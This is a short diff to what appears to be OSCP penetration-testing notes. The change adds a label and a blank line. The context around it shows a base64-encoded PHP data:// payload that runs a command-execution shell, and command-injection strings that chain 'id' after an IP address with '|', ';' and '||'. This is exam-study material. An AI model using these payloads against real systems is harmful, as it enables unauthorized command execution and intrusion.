@@ -218,6 +218,7 @@ data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls
 ```
 
 ### Command Injection
+common cases:
 ```
 <IP> | <Command>  (127.0.0.1 | id)
 <IP> ; <Command>. (127.0.0.1 ; id)
@@ -225,6 +226,7 @@ data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls
 <IP> || id 
 ```
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2194880244
+
 
 
 ### 当遇到login画面，我们有三个思路
